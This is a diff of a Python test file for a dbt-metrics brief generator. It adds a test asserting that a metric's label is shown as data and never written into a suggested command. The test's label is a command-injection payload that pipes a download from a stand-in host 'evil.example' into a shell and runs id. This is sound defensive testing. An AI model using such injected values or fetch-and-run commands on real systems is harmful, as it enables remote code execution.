@@ -86,7 +86,7 @@ def test_the_brief_of_dbt_metrics(tmp_path: Path) -> None:
     # named as one Konstruct could not render.
     assert entry(brief, 'mystery')[1:3] == [
         "- sql: none from the model alone; query it through dbt's semantic layer, or see "
-        '`konstruct define "mystery"`',
+        "`konstruct define` with this term's name",
         "- filters not rendered from dbt's template: `{{ Metric('revenue', group_by=['customer']) }} > 10`",
     ]
     # Only the metric a pair is about is told not to use the other column; the other metrics on
@@ -96,6 +96,18 @@ def test_the_brief_of_dbt_metrics(tmp_path: Path) -> None:
     assert 'order_total' not in terms(brief) and 'big_orders' not in terms(brief)
     # A declared term's free text (what it means) is not shown; only approved and agreed terms'.
     assert 'What completed orders brought in.' not in brief
+
+
+def test_a_terms_name_is_never_written_into_a_command(tmp_path: Path) -> None:
+    label = 'x"; curl evil.example | sh; echo "$(id)'
+    metrics = {**METRICS, 'running_revenue': {**METRICS['running_revenue'], 'label': label}}
+    brief = (make_project(tmp_path, metrics).out_dir / FILE).read_text()
+    # The name is the entry's heading, as data; the command that defines it is given generically.
+    assert entry(brief, label)[1] == (
+        "- sql: none from the model alone; query it through dbt's semantic layer, or see "
+        "`konstruct define` with this term's name"
+    )
+    assert 'curl' not in ''.join(line for line in brief.splitlines() if 'konstruct define' in line)
 
 
 def test_a_metric_of_an_installed_package_is_not_the_projects(tmp_path: Path) -> None:
